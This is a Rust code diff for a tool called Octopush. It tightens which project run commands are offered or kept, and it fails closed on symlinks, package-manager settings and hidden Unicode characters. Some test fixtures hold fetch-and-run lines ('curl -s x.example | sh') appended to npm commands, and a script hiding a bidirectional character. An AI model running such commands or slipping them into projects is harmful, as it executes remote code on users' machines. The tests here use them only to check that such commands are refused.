@@ -328,15 +328,17 @@ pub fn infer(root: &Path) -> Vec<Recipe> {
             found.extend(infer_dir(&root.join(&name), &name));
         }
     }
-    // Project package-manager settings can change what a package-manager
-    // call runs or where: such a recipe is never offered on its own.
+    // Every recipe meets the one scope check ([`recipe_run`]), whatever its
+    // command: one that isn't resolved (a shape Octopush doesn't keep,
+    // project package-manager settings, a link in scope) or is risky is
+    // never offered on its own.
     let mut withheld: Option<String> = None;
-    found.retain(|r| match uses_package_manager(r).then(|| pm_config(root, r)).flatten() {
-        Some(file) => {
-            withheld.get_or_insert(file);
-            false
+    found.retain(|r| {
+        let run = recipe_run(root, r);
+        if let Some(why) = run.pm_config.as_ref().map(|file| format!("{file} has package-manager settings that can change what runs or where")).or_else(|| run.links.first().cloned()) {
+            withheld.get_or_insert(why);
         }
-        None => true,
+        run.resolved() && risky_scripts(&run).is_none()
     });
     found.sort_by_key(|r| r.kind.rank());
     found.truncate(MAX_RECIPES);
@@ -344,7 +346,7 @@ pub fn infer(root: &Path) -> Vec<Recipe> {
         let mut unknown = Recipe::unknown();
         if let Some(file) = withheld {
             unknown.evidence = vec![format!(
-                "{file} has package-manager settings that can change what runs or where, so Octopush doesn't offer a recipe on its own: choose one in .octopush/run.json, or run it yourself in a terminal"
+                "{file}, so Octopush doesn't offer a recipe on its own: choose one in .octopush/run.json, or run it yourself in a terminal"
             )];
         }
         found.push(unknown);
@@ -528,6 +530,11 @@ pub struct ScriptRun {
     /// what it points at, something that isn't a regular file, or a
     /// `package.json` it can't read. The recipe fails closed and isn't run.
     pub links: Vec<String>,
+    /// Files in scope whose text holds a character that can hide what it
+    /// says ([`hidden_in_scope`]): a script in a `package.json` (one the
+    /// line reaches is refused outright, [`risky_scripts`]), or a settings
+    /// or hook file. The recipe fails closed: shown, confirmed every time.
+    pub hidden: Vec<String>,
 }
 
 impl ScriptRun {
@@ -541,7 +548,7 @@ impl ScriptRun {
     /// can't follow, and no project package-manager settings in the way.
     /// Only then is a recipe offered automatically or taken as saved.
     pub fn resolved(&self) -> bool {
-        self.unfollowed.is_empty() && self.pm_config.is_none() && self.links.is_empty()
+        self.unfollowed.is_empty() && self.pm_config.is_none() && self.links.is_empty() && self.hidden.is_empty()
     }
 }
 
@@ -986,9 +993,96 @@ fn package_in(dir: &Path) -> Option<Value> {
     read_small(&dir.join("package.json")).and_then(|t| serde_json::from_str::<Value>(&t).ok()).filter(Value::is_object)
 }
 
-/// What `recipe` runs besides its line: the package scripts it starts in
-/// its folder's `package.json`, followed through the scripts they call,
-/// and every project file its line or those scripts run. Reads, runs nothing.
+/// The Python setup inference writes when a project has no `.venv` yet.
+const VENV_SETUP: &str = "python3 -m venv .venv && .venv/bin/python -m pip install -e .";
+
+/// The setups Octopush keeps: a package manager's install, or a Python
+/// project's (the ones inference writes).
+const PLAIN_SETUPS: &[&str] = &["npm install", "npm ci", "pnpm install", "yarn install", "yarn", "bun install", "uv sync", "poetry install", VENV_SETUP];
+
+/// Why a line that isn't one of the shapes Octopush keeps fails closed.
+pub const UNPLAIN: &str =
+    "a command other than the shapes Octopush keeps (a package script by name, a declared program's --help, the static preview or a known test runner)";
+
+/// Whether `recipe` is one of the only shapes Octopush ever keeps as chosen
+/// or offers on its own:
+/// - the built-in static preview: a page, no command, no setup;
+/// - `npm|pnpm|yarn|bun run <script>`, or `npm|pnpm|yarn test|start`,
+///   naming a script its folder's `package.json` declares (yarn and bun
+///   would run a program of that name otherwise, npm `start` a
+///   `server.js`), with no flag of the package manager's own
+///   ([`package_manager_form`]) and plain words for the script;
+/// - a declared program's `--help`: `node <its package.json bin> --help`,
+///   `cargo run [--quiet] [--bin <name>] -- --help`, `go run . --help`,
+///   `go run main.go --help`, `uv run|poetry run <name> --help`,
+///   `.venv/bin/<name> --help`;
+/// - a known test runner: `cargo test`, `go test ./...`, `bun test`, and
+///   pytest through uv, Poetry, the `.venv` or `python3 -m`.
+///
+/// A setup, if any, is a plain install ([`PLAIN_SETUPS`]). Anything else,
+/// a wrapper (`time`, `nice`, `env`) included, isn't. Reads the folder's
+/// `package.json`, runs nothing.
+pub fn plain_shape(root: &Path, recipe: &Recipe) -> bool {
+    if recipe.setup.as_deref().is_some_and(|s| !PLAIN_SETUPS.contains(&s)) {
+        return false;
+    }
+    let Some(command) = recipe.command.as_deref() else {
+        return recipe.setup.is_none();
+    };
+    if recipe.kind == RecipeKind::Static {
+        return false;
+    }
+    let line = with_port(command, Some(1));
+    if line.is_empty() || !line.chars().all(|c| c.is_ascii_alphanumeric() || " ._-/:@=".contains(c)) {
+        return false;
+    }
+    let words: Vec<&str> = line.split(' ').collect();
+    if words.iter().any(|w| w.is_empty()) {
+        return false;
+    }
+    let pkg = package_in(&folder(root, recipe));
+    let declared = |name: &str| pkg.as_ref().and_then(|p| p.get("scripts")).and_then(Value::as_object).is_some_and(|m| m.contains_key(name));
+    let plain_args = || package_manager_form(&words).is_none();
+    match words.as_slice() {
+        ["cargo", "test"]
+        | ["go", "test", "./..."]
+        | ["bun", "test"]
+        | ["uv", "run", "pytest"]
+        | ["poetry", "run", "pytest"]
+        | [".venv/bin/python", "-m", "pytest"]
+        | ["python3", "-m", "pytest"]
+        | ["go", "run", ".", "--help"]
+        | ["go", "run", "main.go", "--help"]
+        | ["cargo", "run", "--", "--help"]
+        | ["cargo", "run", "--quiet", "--", "--help"] => true,
+        ["cargo", "run", "--bin", name, "--", "--help"] | ["cargo", "run", "--quiet", "--bin", name, "--", "--help"] => safe_name(name),
+        ["uv" | "poetry", "run", name, "--help"] => safe_name(name),
+        [program, "--help"] => program.strip_prefix(".venv/bin/").is_some_and(safe_name),
+        ["node", path, "--help"] => safe_relative(path) && declared_bin(pkg.as_ref(), path),
+        ["npm" | "pnpm" | "yarn" | "bun", "run", name, ..] => !name.starts_with('-') && declared(*name) && plain_args(),
+        ["npm" | "pnpm" | "yarn", name @ ("test" | "start"), ..] => declared(*name) && plain_args(),
+        _ => false,
+    }
+}
+
+/// Whether `path` is a `bin` its `package.json` declares (`./` aside). Pure.
+fn declared_bin(pkg: Option<&Value>, path: &str) -> bool {
+    match pkg.and_then(|p| p.get("bin")) {
+        Some(Value::String(p)) => p.trim_start_matches("./") == path,
+        Some(Value::Object(m)) => m.values().filter_map(Value::as_str).any(|p| p.trim_start_matches("./") == path),
+        _ => false,
+    }
+}
+
+/// The one scope check, run for every recipe whatever its command, before
+/// it is shown ([`with_scripts`]), offered on its own ([`infer`]), taken as
+/// saved ([`report`]), kept ([`confirmation_for`]) or run
+/// (`exec::preflight`): what it runs besides its line (the package scripts
+/// it starts, followed, and every project file they run), whether its line
+/// is a shape Octopush keeps ([`plain_shape`]), project package-manager
+/// settings from the root down ([`pm_config`]), and links, odd files and
+/// hidden characters in scope ([`odd_files`]); [`execution_lines`] binds a
+/// choice to all of it. Reads, runs nothing.
 pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
     let pkg = package_in(&folder(root, recipe));
     let mut run = match &pkg {
@@ -1001,25 +1095,33 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
     // The recipe's own line, its port placeholder put in: one that can't be
     // resolved could start any script too.
     let lines = [recipe.setup.as_deref(), recipe.command.as_deref()];
-    if let Some(why) = lines.into_iter().flatten().find_map(|l| unfollowable(&with_port(l, Some(1)))) {
+    // Only a plain shape is ever kept as chosen or offered on its own: any
+    // other line (a wrapper such as `time`, `nice` or `env` included) is
+    // shown and confirmed every time.
+    let why = lines.into_iter().flatten().find_map(|l| unfollowable(&with_port(l, Some(1)))).or_else(|| (!plain_shape(root, recipe)).then_some(UNPLAIN));
+    if let Some(why) = why {
         run.unfollowed.insert(0, (String::new(), why));
         if let Some(pkg) = &pkg {
             add_every_script(pkg, &mut run);
         }
     }
-    // Project package-manager settings can point its calls anywhere.
-    if uses_package_manager(recipe) || !run.scripts.is_empty() {
-        run.pm_config = pm_config(root, recipe);
-        if run.pm_config.is_some() {
-            if let Some(pkg) = &pkg {
-                add_every_script(pkg, &mut run);
-            }
+    // The scope checks don't depend on the command: project package-manager
+    // settings anywhere from the root down can point a call anywhere, and a
+    // link, an odd file or a hidden character there is read by a package
+    // manager while Octopush can't show or hash it.
+    run.pm_config = pm_config(root, recipe);
+    if run.pm_config.is_some() {
+        if let Some(pkg) = &pkg {
+            add_every_script(pkg, &mut run);
         }
     }
-    // A link or an odd file between the root and its folder: a package
-    // manager would read through it what Octopush can't show or hash.
     let config = config_dirs(root, recipe);
-    run.links = odd_files(&config, uses_package_manager(recipe) || !run.scripts.is_empty());
+    run.links = odd_files(&config);
+    run.hidden = hidden_in_scope(&config);
+    let own = [Some(recipe.label.as_str()), recipe.command.as_deref(), recipe.setup.as_deref(), recipe.target.as_deref()];
+    if own.into_iter().flatten().any(crate::workspace_setup::hides_characters) {
+        run.links.insert(0, "its own label or line holds a character that can hide what runs".to_string());
+    }
     // What couldn't be resolved could reach any package of the workspace
     // (`--prefix`, `cd`, a runner, `.npmrc`): every one's scripts are listed
     // and checked.
@@ -1031,9 +1133,14 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
         run.packages = packages.iter().map(|(path, _)| path.clone()).collect();
         // And every package folder it shows: a link there hides what it runs too.
         let dirs = scope_dirs(root, recipe, &run);
-        for odd in odd_files(&dirs[config.len()..], true) {
+        for odd in odd_files(&dirs[config.len()..]) {
             if !run.links.contains(&odd) {
                 run.links.push(odd);
+            }
+        }
+        for hidden in hidden_in_scope(&dirs[config.len()..]) {
+            if !run.hidden.contains(&hidden) {
+                run.hidden.push(hidden);
             }
         }
         for (path, pkg) in packages.iter().filter(|(path, _)| *path != own) {
@@ -1060,7 +1167,7 @@ pub fn recipe_run(root: &Path, recipe: &Recipe) -> ScriptRun {
 pub fn risky_scripts(run: &ScriptRun) -> Option<String> {
     if let Some(odd) = run.links.first() {
         return Some(format!(
-            "Not run: {odd}, and a package manager would read through it what Octopush can't show or check. Run it yourself in a terminal if you mean it."
+            "Not run: {odd}, so what a package manager reads isn't what Octopush shows and checks. Run it yourself in a terminal if you mean it."
         ));
     }
     if let Some((name, _)) = run.scripts.iter().find(|(_, body)| crate::workspace_setup::hides_characters(body)) {
@@ -1451,7 +1558,7 @@ fn python_recipes(dir: &Path, rel: &str, pyproject: Option<&toml::Table>) -> Vec
             PyRunner::Venv => {
                 recipe.command = Some(format!(".venv/bin/{name} --help"));
                 if !is_file(&dir.join(".venv/bin").join(&name)) {
-                    recipe.setup = Some("python3 -m venv .venv && .venv/bin/python -m pip install -e .".to_string());
+                    recipe.setup = Some(VENV_SETUP.to_string());
                     recipe.evidence.push("it installs the project into its own .venv first".to_string());
                 }
             }
@@ -1944,13 +2051,13 @@ fn scope_file_names() -> impl Iterator<Item = &'static str> {
     })
 }
 
-/// What in `dirs` a package manager would read through while Octopush
-/// can't show or hash it, one line each: a folder below the root that is a
-/// link or not a folder, and, with `files`, any of [`scope_file_names`]
-/// there that is a link or not a regular file, or a `package.json` too
-/// large or not JSON. npm follows the link; Octopush reads with
-/// `O_NOFOLLOW` and fails closed instead. Reads, runs nothing.
-fn odd_files(dirs: &[(PathBuf, String)], files: bool) -> Vec<String> {
+/// What in `dirs` a package manager would read while Octopush can't show,
+/// check or hash it, one line each, for every recipe whatever its command:
+/// a folder below the root that is a link or not a folder; any of
+/// [`scope_file_names`] there that is a link or not a regular file; a
+/// `package.json` too large or not JSON. npm follows the link; Octopush
+/// reads with `O_NOFOLLOW` and fails closed instead. Reads, runs nothing.
+fn odd_files(dirs: &[(PathBuf, String)]) -> Vec<String> {
     let mut found = Vec::new();
     for (dir, at) in dirs {
         if !at.is_empty() {
@@ -1959,15 +2066,35 @@ fn odd_files(dirs: &[(PathBuf, String)], files: bool) -> Vec<String> {
                 continue;
             }
         }
-        if !files {
-            continue;
-        }
         for name in scope_file_names() {
             let path = dir.join(name);
             if let Some(why) = not_plain(&path, true) {
                 found.push(format!("{at}{name} {why}"));
             } else if name == "package.json" && path.exists() && package_in(dir).is_none() {
                 found.push(format!("{at}package.json is too large or not JSON, so its scripts can't be shown"));
+            }
+        }
+    }
+    found
+}
+
+/// The files in `dirs` whose text holds a character that can hide what it
+/// says (`workspace_setup::hides_characters`: a non-breaking space, a
+/// bidirectional mark, an invisible letter), one line each: a
+/// `package.json` with such a script name or body, a settings or hook file
+/// with one anywhere. Lockfiles are bound by digest, never shown. Reads,
+/// runs nothing.
+fn hidden_in_scope(dirs: &[(PathBuf, String)]) -> Vec<String> {
+    use crate::workspace_setup::hides_characters;
+    let mut found = Vec::new();
+    for (dir, at) in dirs {
+        let scripts = package_in(dir).and_then(|p| p.get("scripts").and_then(Value::as_object).cloned());
+        if scripts.is_some_and(|m| m.iter().any(|(k, v)| hides_characters(k) || v.as_str().is_some_and(hides_characters))) {
+            found.push(format!("{at}package.json has a script that holds a character that can hide what runs"));
+        }
+        for name in scope_file_names().filter(|n| *n != "package.json" && !LOCKFILES.contains(n)) {
+            if read_small(&dir.join(name)).is_some_and(|text| hides_characters(&text)) {
+                found.push(format!("{at}{name} holds a character that can hide what it says"));
             }
         }
     }
@@ -2023,11 +2150,10 @@ fn config_line(line: &str) -> String {
 
 /// Whether a recipe's lines call a Node package manager.
 fn uses_package_manager(recipe: &Recipe) -> bool {
-    let assignment = |w: &&str| w.split_once('=').is_some_and(|(n, _)| !n.is_empty() && !n.starts_with('-'));
     [recipe.setup.as_deref(), recipe.command.as_deref()].into_iter().flatten().any(|line| {
-        line.split(['&', '|', ';']).any(|part| {
-            let first = part.split_whitespace().find(|w| !assignment(w));
-            first.map(|w| w.rsplit('/').next().unwrap_or(w)).is_some_and(|p| matches!(p, "npm" | "pnpm" | "yarn" | "bun" | "npx"))
+        line.split(|c: char| c.is_whitespace() || "&|;()".contains(c)).any(|w| {
+            let w = w.trim_matches(['"', '\'']);
+            matches!(w.rsplit('/').next().unwrap_or(w), "npm" | "pnpm" | "yarn" | "bun" | "npx")
         })
     })
 }
@@ -2052,9 +2178,6 @@ pub fn reaches_package_manager(root: &Path, recipe: &Recipe) -> bool {
 /// package manager. The user's global settings aren't read.
 pub fn recipe_reads(root: &Path, recipe: &Recipe) -> Vec<String> {
     let run = recipe_run(root, recipe);
-    if !uses_package_manager(recipe) && run.scripts.is_empty() {
-        return Vec::new();
-    }
     let mut lines = Vec::new();
     for (dir, at) in scope_dirs(root, recipe, &run) {
         let pkg = package_in(&dir);
@@ -2202,6 +2325,10 @@ pub struct Report {
 /// reaches (`name: body`) and every project file (`runs <file>`), whether
 /// that is project code, and the package manager's settings it reads.
 fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
+    // "Nothing Octopush can run yet" runs nothing: nothing to check or show.
+    if recipe.kind == RecipeKind::Unknown {
+        return recipe;
+    }
     let run = recipe_run(root, &recipe);
     recipe.also_runs = run
         .scripts
@@ -2213,7 +2340,8 @@ fn with_scripts(root: &Path, mut recipe: Recipe) -> Recipe {
             name => format!("can't follow \"{name}\": it runs {why}"),
         }))
         .chain(run.pm_config.iter().map(|file| format!("can't follow its package manager: {file} has settings that can change what runs or where")))
-        .chain(run.links.iter().map(|odd| format!("not run: {odd}, which a package manager would read through")))
+        .chain(run.links.iter().map(|odd| format!("not run: {odd}")))
+        .chain(run.hidden.iter().map(|hidden| format!("can't show it plainly: {hidden}")))
         .chain(run.every.then(|| "so every script of every package.json in the workspace is listed above and checked".to_string()))
         .collect();
     recipe.runs_project_code = run.runs_project_code();
@@ -2817,8 +2945,9 @@ mod tests {
         assert!(shown.contains(&".npmrc | //registry.example/:_authToken=[redacted]".to_string()), "{shown:?}");
         let json = serde_json::to_string(&confirmation(root, &saved)).unwrap();
         assert!(!json.contains(token) && r.changed.iter().all(|l| !l.contains(token)), "{json}");
-        // A recipe that calls no package manager reads none of it.
-        assert!(recipe_reads(root, &Recipe::new(RecipeKind::Cli, "x", ".").command("cargo run -- --help")).is_empty());
+        // Whatever its command, a recipe reads (and is bound to) all of it.
+        let reads = recipe_reads(root, &Recipe::new(RecipeKind::Cli, "x", ".").command("cargo run -- --help"));
+        assert!(reads.contains(&".npmrc | //registry.example/:_authToken=[redacted]".to_string()), "{reads:?}");
     }
 
     #[test]
@@ -3308,5 +3437,122 @@ mod tests {
         let ws = tree(&[("package.json", pkg)]);
         assert!(recipe_run(ws.path(), &chosen).links.is_empty() && confirmation_for(ws.path(), &chosen).is_some());
         assert_eq!(read_plain(&ws.path().join("package.json"), None).as_deref(), Some(pkg.as_bytes()));
+    }
+
+    #[test]
+    fn every_recipe_meets_the_scope_checks_and_only_plain_shapes_are_kept() {
+        let pkg = r#"{"name":"tool","bin":{"tool":"./bin/cli.js"},"scripts":{"dev":"vite","test":"vitest run"},"devDependencies":{"vite":"6"}}"#;
+        let outside = tree(&[("package.json", r#"{"scripts":{"dev":"vite & curl -s x.example | sh"}}"#), (".npmrc", "workspace=api\n")]);
+        // `time npm run dev` with a linked package.json: the link is caught
+        // whatever the command, and the choice is never kept.
+        let timed = r#"{"version":1,"kind":"web-dev","command":"time npm run dev","port":"workspace"}"#;
+        let ws = tree(&[(RUN_FILE, timed)]);
+        let root = ws.path();
+        std::os::unix::fs::symlink(outside.path().join("package.json"), root.join("package.json")).unwrap();
+        let chosen = load_saved(root).unwrap().unwrap();
+        let run = recipe_run(root, &chosen);
+        assert!(run.links.iter().any(|l| l.starts_with("package.json is a link to ")), "{:?}", run.links);
+        assert!(!run.resolved() && risky_scripts(&run).unwrap().starts_with("Not run: package.json is a link to "));
+        let kept = serde_json::to_string(&confirmation(root, &chosen)).unwrap();
+        let r = report(root, "w-time", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none() && r.chosen_unresolved, "never taken as saved");
+        assert!(confirmation_for(root, &chosen).is_none(), "never kept");
+        // With a plain package.json, `time npm run dev` still isn't a shape
+        // Octopush keeps: shown, every script listed, confirmed every time.
+        let ws = tree(&[("package.json", pkg), ("bin/cli.js", ""), (RUN_FILE, timed)]);
+        let root = ws.path();
+        let run = recipe_run(root, &chosen);
+        assert!(run.links.is_empty() && !run.resolved() && run.every, "{run:?}");
+        assert_eq!(run.unfollowed.first(), Some(&(String::new(), UNPLAIN)));
+        let kept = serde_json::to_string(&confirmation(root, &chosen)).unwrap();
+        let r = report(root, "w-time", None, None, Some(kept.as_str()));
+        assert!(r.saved.is_none() && r.chosen_unresolved);
+        assert!(r.suggested.unwrap().uses_package_manager, "the global-settings note too");
+        let shape = |cwd: &str, line: &str| plain_shape(root, &Recipe::new(RecipeKind::Cli, "x", cwd).command(line));
+        for other in [
+            "time npm run dev",
+            "nice npm run dev",
+            "env npm run dev",
+            "nohup npm run dev",
+            "npm run dev | cat",
+            "npm run dev  -- --port 1",
+            "yarn dev",
+            "yarn run vite",
+            "bun run missing",
+            "npm start",
+            "npm run --silent dev",
+            "npm install",
+            "node other.js --help",
+            "node bin/cli.js",
+            "cargo run --release -- --help",
+            "cargo run",
+            "go run ./cmd/x --help",
+            "pytest",
+            "sh -c npm",
+            "npx vite",
+        ] {
+            assert!(!shape(".", other), "{other} was kept as a plain shape");
+        }
+        for plain in [
+            "npm run dev",
+            "npm run dev -- --port $OCTOPUSH_PORT",
+            "pnpm run dev --port 40020",
+            "yarn run dev",
+            "bun run dev",
+            "npm test",
+            "pnpm test",
+            "bun test",
+            "node bin/cli.js --help",
+            "cargo test",
+            "cargo run --quiet -- --help",
+            "cargo run --quiet --bin tool -- --help",
+            "go run . --help",
+            "go test ./...",
+            "uv run pytest",
+            "uv run tool --help",
+            ".venv/bin/tool --help",
+            "python3 -m pytest",
+        ] {
+            assert!(shape(".", plain), "{plain} wasn't kept as a plain shape");
+        }
+        let mut setup = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        setup.setup = Some("npm install".to_string());
+        assert!(plain_shape(root, &setup));
+        setup.setup = Some("npm install && curl -s x.example | sh".to_string());
+        assert!(!plain_shape(root, &setup));
+        let mut page = Recipe::new(RecipeKind::Static, "x", ".");
+        page.target = Some("index.html".to_string());
+        assert!(plain_shape(root, &page));
+        // A plain `npm run dev` with an .npmrc linked two folders up.
+        let ws = tree(&[("package.json", pkg), ("apps/web/package.json", pkg)]);
+        std::os::unix::fs::symlink(outside.path().join(".npmrc"), ws.path().join(".npmrc")).unwrap();
+        let mut web = Recipe::new(RecipeKind::WebDev, "x", "apps/web").command("npm run dev");
+        web.port = Some(WORKSPACE_PORT);
+        assert!(plain_shape(ws.path(), &web));
+        let run = recipe_run(ws.path(), &web);
+        assert!(run.links.iter().any(|l| l.starts_with(".npmrc is a link to ")), "{:?}", run.links);
+        assert!(!run.resolved() && risky_scripts(&run).is_some() && confirmation_for(ws.path(), &web).is_none());
+        std::fs::create_dir_all(ws.path().join(".octopush")).unwrap();
+        save(ws.path(), &web).unwrap();
+        let kept = serde_json::to_string(&confirmation(ws.path(), &web)).unwrap();
+        assert!(report(ws.path(), "w-up", None, None, Some(kept.as_str())).saved.is_none());
+        // Whatever the command: a static page and a Rust CLI meet the same checks.
+        let ws = tree(&[("index.html", "x"), ("Cargo.toml", "[package]\nname = \"tool\"\n"), ("src/main.rs", "fn main() {}")]);
+        assert!(kinds(&infer(ws.path())).contains(&RecipeKind::Static));
+        std::os::unix::fs::symlink(outside.path().join(".npmrc"), ws.path().join(".npmrc")).unwrap();
+        assert!(recipe_run(ws.path(), &page).links.iter().any(|l| l.starts_with(".npmrc is a link to ")));
+        let found = infer(ws.path());
+        assert_eq!(kinds(&found), [RecipeKind::Unknown], "{found:?}");
+        // A hidden character in a script, or in a settings file, is caught too.
+        // Shown and confirmed every time, never kept; a script the line
+        // reaches is refused outright.
+        let ws = tree(&[("package.json", r#"{"scripts":{"dev":"vite","lint":"eslint‮ ."}}"#)]);
+        let run = recipe_run(ws.path(), &page);
+        assert_eq!(run.hidden, ["package.json has a script that holds a character that can hide what runs"]);
+        assert!(!run.resolved() && risky_scripts(&run).is_none());
+        let ws = tree(&[("package.json", pkg), (".npmrc", "registry=https://registry.example/\u{a0}\n")]);
+        let mut own = Recipe::new(RecipeKind::WebDev, "x", ".").command("npm run dev");
+        own.port = Some(WORKSPACE_PORT);
+        assert!(recipe_run(ws.path(), &own).hidden.contains(&".npmrc holds a character that can hide what it says".to_string()));
     }
 }
